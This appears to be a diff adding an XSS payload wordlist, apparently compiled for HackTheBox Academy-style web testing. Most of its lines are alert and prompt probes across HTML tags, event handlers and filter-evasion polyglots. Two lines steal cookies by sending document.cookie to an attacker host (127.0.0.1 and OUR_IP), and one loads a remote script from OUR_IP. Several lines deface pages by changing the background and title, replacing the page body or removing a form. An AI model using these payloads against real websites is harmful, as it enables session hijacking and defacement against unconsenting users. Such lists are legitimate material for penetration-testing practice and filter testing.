@@ -1,0 +1,120 @@
+<script>alert(1)</script>
+<script>alert(window.origin)</script>
+<plaintext>
+<img src=x onerror=alert(1)>
+<img src="" onerror=alert(window.origin)>
+"><svg/onload=alert(1)>
+javascript:alert(1)
+<script>new Image().src='http://127.0.0.1/?c='+document.cookie</script>
+<body onload=alert(1)>
+'"><iframe src=javascript:alert(1)>
+<script>print()</script>
+<script>document.body.style.background = "#141d2b"</script>
+<script>document.body.background = "https://www.hackthebox.eu/images/logo-htb.svg"</script>
+<script>document.title = 'HackTheBox Academy'</script>
+<script>document.getElementsByTagName('body')[0].innerHTML = 'text'</script>
+<script>document.getElementById('urlform').remove();</script>
+<script src="http://OUR_IP/script.js"></script>
+<script>new Image().src='http://OUR_IP/index.php?c='+document.cookie</script>
+';alert(String.fromCharCode(88,83,83))//';alert(String.fromCharCode(88,83,83))//";alert(String.fromCharCode(88,83,83))//";alert(String.fromCharCode(88,83,83))//--></SCRIPT>">'><SCRIPT>alert(String.fromCharCode(88,83,83))</SCRIPT>
+“ onclick=alert(1)//<button ‘ onclick=alert(1)//> */ alert(1)//
+'">><marquee><img src=x onerror=confirm(1)></marquee>"></plaintext\></|\><plaintext/onmouseover=prompt(1)><script>prompt(1)</script>@gmail.com<isindex formaction=javascript:alert(/XSS/) type=submit>'-->"></script><script>alert(1)</script>"><img/id="confirm&lpar;1)"/alt="/"src="/"onerror=eval(id&%23x29;>'"><img src="http://i.imgur.com/P8mL8.jpg">
+javascript://'/</title></style></textarea></script>--><p" onclick=alert()//>*/alert()/*
+javascript://--></script></title></style>"/</textarea>*/<alert()/*' onclick=alert()//>a
+javascript://</title>"/</script></style></textarea/-->*/<alert()/*' onclick=alert()//>/
+javascript://</title></style></textarea>--></script><a"//' onclick=alert()//>*/alert()/*
+javascript://'//" --></textarea></style></script></title><b onclick= alert()//>*/alert()/*
+javascript://</title></textarea></style></script --><li '//" '*/alert()/*', onclick=alert()//
+javascript:alert()//--></script></textarea></style></title><a"//' onclick=alert()//>*/alert()/*
+--></script></title></style>"/</textarea><a' onclick=alert()//>*/alert()/*
+/</title/'/</style/</script/</textarea/--><p" onclick=alert()//>*/alert()/*
+javascript://--></title></style></textarea></script><svg "//' onclick=alert()//
+/</title/'/</style/</script/--><p" onclick=alert()//>*/alert()/*
+jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e
+<a draggable="true" ondrag="alert(1)">test</a>
+<a draggable="true" ondragend="alert(1)">test</a>
+<a draggable="true" ondragenter="alert(1)">test</a>
+<a draggable="true" ondragleave="alert(1)">test</a>
+<a draggable="true" ondragstart="alert(1)">test</a>
+<a id=x tabindex=1 onactivate=alert(1)></a>
+<a id=x tabindex=1 onbeforeactivate=alert(1)></a>
+<a id=x tabindex=1 onbeforedeactivate=alert(1)></a><input autofocus>
+<a id=x tabindex=1 ondeactivate=alert(1)></a><input id=y autofocus>
+<a id=x tabindex=1 onfocus=alert(1)></a>
+<a id=x tabindex=1 onfocusin=alert(1)></a>
+<a onbeforecopy="alert(1)" contenteditable>test</a>
+<a onbeforecut="alert(1)" contenteditable>test</a>
+<a onbeforepaste="alert(1)" contenteditable>test</a>
+<a onblur=alert(1) tabindex=1 id=x></a><input autofocus>
+<a onclick="alert(1)">test</a>
+<a oncontextmenu="alert(1)">test</a>
+<a oncopy="alert(1)" contenteditable>test</a>
+<a oncut="alert(1)" contenteditable>test</a>
+<a ondblclick="alert(1)">test</a>
+<a onfocusout=alert(1) tabindex=1 id=x></a><input autofocus>
+<a onkeydown="alert(1)" contenteditable>test</a>
+<a onkeypress="alert(1)" contenteditable>test</a>
+<a onkeyup="alert(1)" contenteditable>test</a>
+<a onmousedown="alert(1)">test</a>
+<a onmouseenter="alert(1)">test</a>
+<a onmouseleave="alert(1)">test</a>
+<a onmousemove="alert(1)">test</a>
+<a onmouseout="alert(1)">test</a>
+<a onmouseover="alert(1)">test</a>
+<a onmouseup="alert(1)">test</a>
+<a onpaste="alert(1)" contenteditable>test</a>
+<abbr draggable="true" ondrag="alert(1)">test</abbr>
+<abbr draggable="true" ondragend="alert(1)">test</abbr>
+<abbr draggable="true" ondragenter="alert(1)">test</abbr>
+<abbr draggable="true" ondragleave="alert(1)">test</abbr>
+<abbr draggable="true" ondragstart="alert(1)">test</abbr>
+<abbr id=x tabindex=1 onactivate=alert(1)></abbr>
+<abbr id=x tabindex=1 onbeforeactivate=alert(1)></abbr>
+<abbr id=x tabindex=1 onbeforedeactivate=alert(1)></abbr><input autofocus>
+<abbr id=x tabindex=1 ondeactivate=alert(1)></abbr><input id=y autofocus>
+<abbr id=x tabindex=1 onfocus=alert(1)></abbr>
+<abbr id=x tabindex=1 onfocusin=alert(1)></abbr>
+<abbr onbeforecopy="alert(1)" contenteditable>test</abbr>
+<abbr onbeforecut="alert(1)" contenteditable>test</abbr>
+<abbr onbeforepaste="alert(1)" contenteditable>test</abbr>
+<abbr onblur=alert(1) tabindex=1 id=x></abbr><input autofocus>
+<abbr onclick="alert(1)">test</abbr>
+<abbr oncontextmenu="alert(1)">test</abbr>
+<abbr oncopy="alert(1)" contenteditable>test</abbr>
+<abbr oncut="alert(1)" contenteditable>test</abbr>
+<abbr ondblclick="alert(1)">test</abbr>
+<abbr onfocusout=alert(1) tabindex=1 id=x></abbr><input autofocus>
+<abbr onkeydown="alert(1)" contenteditable>test</abbr>
+<abbr onkeypress="alert(1)" contenteditable>test</abbr>
+<abbr onkeyup="alert(1)" contenteditable>test</abbr>
+<abbr onmousedown="alert(1)">test</abbr>
+<abbr onmouseenter="alert(1)">test</abbr>
+<abbr onmouseleave="alert(1)">test</abbr>
+<abbr onmousemove="alert(1)">test</abbr>
+<abbr onmouseout="alert(1)">test</abbr>
+<abbr onmouseover="alert(1)">test</abbr>
+<abbr onmouseup="alert(1)">test</abbr>
+<abbr onpaste="alert(1)" contenteditable>test</abbr>
+<acronym draggable="true" ondrag="alert(1)">test</acronym>
+<acronym draggable="true" ondragend="alert(1)">test</acronym>
+<acronym draggable="true" ondragenter="alert(1)">test</acronym>
+<acronym draggable="true" ondragleave="alert(1)">test</acronym>
+<acronym draggable="true" ondragstart="alert(1)">test</acronym>
+<acronym id=x tabindex=1 onactivate=alert(1)></acronym>
+<acronym id=x tabindex=1 onbeforeactivate=alert(1)></acronym>
+<acronym id=x tabindex=1 onbeforedeactivate=alert(1)></acronym><input autofocus>
+<acronym id=x tabindex=1 ondeactivate=alert(1)></acronym><input id=y autofocus>
+<acronym id=x tabindex=1 onfocus=alert(1)></acronym>
+<acronym id=x tabindex=1 onfocusin=alert(1)></acronym>
+<acronym onbeforecopy="alert(1)" contenteditable>test</acronym>
+<acronym onbeforecut="alert(1)" contenteditable>test</acronym>
+<acronym onbeforepaste="alert(1)" contenteditable>test</acronym>
+<acronym onblur=alert(1) tabindex=1 id=x></acronym><input autofocus>
+<acronym onclick="alert(1)">test</acronym>
+"onclick=prompt(8)><svg/onload=prompt(8)>"@x.y
+<image/src/onerror=prompt(8)>
+<img/src/onerror=prompt(8)>
+<image src/onerror=prompt(8)>
+<img src/onerror=prompt(8)>
+<image src =q onerror=prompt(8)>
+<img src =q onerror=prompt(8)>
